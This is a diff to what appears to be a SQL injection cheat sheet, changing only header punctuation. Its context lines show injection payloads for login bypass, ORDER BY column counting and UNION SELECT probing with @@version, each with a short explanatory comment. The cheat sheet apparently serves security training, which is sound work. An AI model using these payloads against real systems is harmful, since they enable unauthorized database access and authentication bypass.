@@ -105,14 +105,14 @@ admin')-- -                                                 # when the real quer
 SELECT * FROM ports UNION SELECT * FROM ships               # combine results from two SELECTs; requires equal column count + compatible types
 ```
 
-### UNION Injection -- column count discovery
+### UNION Injection - column count discovery
 
 ```
 ' order by 1-- -                                            # increment until it errors; last success = column count
 cn' UNION select 1,2,3-- -                                   # trial UNION with placeholder column count; increment until it succeeds
 ```
 
-### UNION Injection -- confirm injection + find reflected column
+### UNION Injection - confirm injection + find reflected column
 
 ```
 cn' UNION select 1,@@version,3,4-- -                         # place a real function in place of a junk number to confirm + locate reflected column
